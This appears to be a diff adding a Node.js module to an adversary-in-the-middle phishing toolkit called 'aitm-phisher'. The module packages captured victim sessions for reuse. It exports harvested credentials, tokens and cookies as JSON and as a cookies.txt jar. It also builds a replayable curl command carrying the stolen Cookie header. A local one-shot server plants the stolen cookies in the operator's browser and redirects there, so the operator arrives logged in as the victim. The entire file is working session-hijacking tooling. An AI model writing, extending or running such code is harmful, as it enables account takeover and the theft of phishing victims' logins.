@@ -1,0 +1,229 @@
+'use strict';
+
+// Session exports + the "open live session" one-shot cookie injector.
+//
+// All four export actions live here so the renderer is a thin view:
+//   cookies.txt   Netscape jar
+//   curl          replayable command with the full Cookie header
+//   JSON          structured snapshot (creds + cookies + request context)
+//   open-live     one-shot local endpoint that plants the cookies and 302s to
+//                 the origin, so the default browser lands logged in.
+
+const http = require('http');
+const crypto = require('crypto');
+const { CookieJar } = require('./proxy/cookies');
+
+function jarFromSnapshot(snapshot, sessionId) {
+  const jar = new CookieJar({ id: sessionId });
+  jar.clock = () => Date.now();
+  for (const c of snapshot || []) {
+    jar.cookies.set(`${c.name}\u0000${(c.domain || '').toLowerCase()}\u0000${c.path || '/'}`, { ...c });
+  }
+  return jar;
+}
+
+// Build the JSON export. Shape is stable and versioned so downstream tooling
+// (and the curl importer) can rely on it.
+function buildJsonExport({ session, phishlet, snapshot, cookies, request }) {
+  const creds = {};
+  for (const c of session.captures || []) {
+    if (c.kind === 'credential' && !(c.name in creds)) creds[c.name] = c.value;
+  }
+  const tokens = {};
+  for (const c of session.captures || []) {
+    if (c.kind === 'token') tokens[c.name] = c.value;
+  }
+  return {
+    format: 'aitm-phisher/session@1',
+    exportedAt: new Date().toISOString(),
+    session: {
+      id: session.id,
+      phishlet: session.phishlet,
+      host: session.host,
+      status: session.status,
+      firstSeen: session.first_seen,
+      lastSeen: session.last_seen,
+      ip: session.ip,
+      userAgent: session.user_agent,
+      referer: session.referer
+    },
+    target: {
+      name: phishlet?.name || session.phishlet,
+      domain: phishlet?.targetDomain || phishlet?.target_domain || ''
+    },
+    credentials: creds,
+    tokens,
+    cookies: (cookies || []).map((c) => ({
+      name: c.name,
+      value: c.value,
+      domain: c.domain || '',
+      path: c.path || '/',
+      secure: Boolean(c.secure),
+      httpOnly: Boolean(c.httpOnly),
+      sameSite: c.sameSite || '',
+      expires: c.expires || null,
+      origHost: c.origHost || '',
+      prefix: c.name.startsWith('__Host-') ? '__Host-' : c.name.startsWith('__Secure-') ? '__Secure-' : ''
+    })),
+    snapshotAt: snapshot?.at || null,
+    request: request || null,
+    captures: (session.captures || []).map((c) => ({
+      at: c.at, kind: c.kind, name: c.name, source: c.source, url: c.url, method: c.method
+    }))
+  };
+}
+
+function buildCookiesTxt(cookies, sessionId) {
+  const jar = jarFromSnapshot(cookies, sessionId);
+  return jar.toNetscape();
+}
+
+function buildCurl(cookies, { url, method = 'GET', body = null, userAgent = null } = {}) {
+  const jar = jarFromSnapshot(cookies, 'export');
+  const header = jar.snapshot().map((c) => `${c.name}=${c.value}`).join('; ');
+  const ua = userAgent ||
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36';
+  const lines = [
+    `curl '${url}' \\`,
+    `  -X ${method} \\`,
+    `  -H 'Cookie: ${header.replace(/'/g, "'\\''")}' \\`,
+    `  -H 'User-Agent: ${ua.replace(/'/g, "'\\''")}'`
+  ];
+  if (body) {
+    lines[lines.length - 1] += ' \\';
+    lines.push(`  --data-raw '${String(body).replace(/'/g, "'\\''")}'`);
+  }
+  lines.push('  --compressed');
+  return lines.join('\n');
+}
+
+// ------------------------------------------------------- open live session
+
+// One-shot endpoints. Each token is single-use and short-lived; the endpoint
+// answers with Set-Cookie for the origin host then redirects there. Binding a
+// token to a loopback address keeps a stray request from leaking the jar.
+class LiveSessionStore {
+  constructor(options = {}) {
+    this.ttlMs = options.ttlMs || 120000;
+    this.clock = options.clock || (() => Date.now());
+    this.tokens = new Map();
+    this.secret = options.secret || crypto.randomBytes(24).toString('hex');
+    this.port = options.port || 0;
+    this.server = null;
+    this.host = options.host || '127.0.0.1';
+  }
+
+  register({ cookies, targetUrl, phishHost }) {
+    const token = crypto.randomBytes(16).toString('base64url');
+    this.tokens.set(token, {
+      token,
+      cookies: cookies || [],
+      targetUrl: targetUrl || `https://${phishHost}/`,
+      phishHost: phishHost || '',
+      createdAt: this.clock(),
+      used: false
+    });
+    return token;
+  }
+
+  url(token) {
+    return `http://${this.host}:${this.port}/open/${token}`;
+  }
+
+  take(token) {
+    const entry = this.tokens.get(token);
+    if (!entry) return { ok: false, reason: 'unknown token' };
+    if (entry.used) return { ok: false, reason: 'token already used' };
+    if (this.clock() - entry.createdAt > this.ttlMs) {
+      this.tokens.delete(token);
+      return { ok: false, reason: 'token expired' };
+    }
+    entry.used = true;
+    this.tokens.delete(token);
+    return { ok: true, entry };
+  }
+
+  // Cookie header value for the redirect target. Only cookies the browser can
+  // actually store for that origin are included, so we do not set a Domain the
+  // origin would reject.
+  cookieHeaderFor(entry) {
+    return entry.cookies
+      .filter((c) => c && c.name)
+      .map((c) => `${c.name}=${c.value}`)
+      .join('; ');
+  }
+
+  start() {
+    if (this.server) return Promise.resolve({ port: this.port });
+    this.server = http.createServer((req, res) => this.handle(req, res));
+    return new Promise((resolve, reject) => {
+      this.server.once('error', reject);
+      this.server.listen(this.port, this.host, () => {
+        this.port = this.server.address().port;
+        resolve({ port: this.port });
+      });
+    });
+  }
+
+  handle(req, res) {
+    const url = new URL(req.url, `http://${this.host}`);
+    if (!url.pathname.startsWith('/open/')) {
+      res.writeHead(404, { 'content-type': 'text/plain', 'content-length': 9 });
+      return res.end('not found');
+    }
+    const token = url.pathname.slice('/open/'.length);
+    const taken = this.take(token);
+    if (!taken.ok) {
+      const body = `<!DOCTYPE html><meta charset="utf-8"><title>Expired</title><p>This session link has expired or was already used.</p>`;
+      res.writeHead(410, { 'content-type': 'text/html; charset=utf-8', 'content-length': Buffer.byteLength(body) });
+      return res.end(body);
+    }
+    const { entry } = taken;
+    const target = entry.targetUrl;
+    let origin;
+    try {
+      origin = new URL(target).origin;
+    } catch (err) {
+      res.writeHead(400, { 'content-type': 'text/plain' });
+      return res.end('bad target');
+    }
+
+    // Set each cookie individually so path/secure/domain survive. A browser
+    // will not store a Domain that does not cover the target, so a
+    // domain-scoped cookie is emitted as-is and a host-only one is scoped to
+    // the target host.
+    const headers = { location: target, 'cache-control': 'no-store' };
+    const setCookies = entry.cookies
+      .filter((c) => c && c.name)
+      .map((c) => {
+        const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
+        if (c.domain) parts.push(`Domain=${c.domain.replace(/^\./, '')}`);
+        if (c.secure !== false) parts.push('Secure');
+        if (c.httpOnly) parts.push('HttpOnly');
+        if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
+        return parts.join('; ');
+      });
+    if (setCookies.length) headers['set-cookie'] = setCookies;
+
+    res.writeHead(302, headers);
+    res.end();
+  }
+
+  stop() {
+    const server = this.server;
+    this.server = null;
+    if (!server) return Promise.resolve();
+    return new Promise((resolve) => {
+      server.close(() => resolve());
+      if (server.closeAllConnections) server.closeAllConnections();
+    });
+  }
+}
+
+module.exports = {
+  buildJsonExport,
+  buildCookiesTxt,
+  buildCurl,
+  jarFromSnapshot,
+  LiveSessionStore
+};
